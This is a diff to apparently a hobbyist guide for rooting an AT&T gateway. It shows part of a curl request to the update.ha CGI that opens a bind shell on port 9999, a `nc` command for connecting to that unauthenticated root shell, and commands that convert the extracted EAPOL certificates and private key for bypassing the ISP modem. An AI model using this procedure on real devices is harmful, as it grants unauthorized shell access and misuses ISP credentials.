@@ -56,7 +56,7 @@ curl -s -b "$CJ" -c "$CJ" "http://$GW/cgi-bin/update.ha" \
 sleep 3; (exec 3<>/dev/tcp/$GW/9999) 2>/dev/null && echo OPEN || echo closed
 ```
 
-`OPEN` → connect with `nc $GW 9999` (bare `/bin/sh`, type blind). The shell dies on reboot and
+`OPEN` → connect from your Linux box with `nc $GW 9999` (bare `/bin/sh`, type blind). The shell dies on reboot and
 installs nothing persistent. If `closed`, the injection is patched on your build
 
 ---
@@ -112,11 +112,12 @@ diff <(openssl x509 -in eapol/client.der -inform DER -noout -modulus) \
 
 Convert to PEM if you prefer it over DER:
 ```bash
-openssl x509 -inform DER -in eapol/client.der     -out client.pem
+openssl x509 -inform DER -in eapol/client.der -out client.pem
 openssl rsa  -inform DER -in eapol/privatekey.der -out private.pem
 cp eapol/ca.pem ca.pem
 ```
 
+You can now use these certificates in `wpa_supplicant` to bypass your AT&T modem!
 ---
 
 ## Credits & references
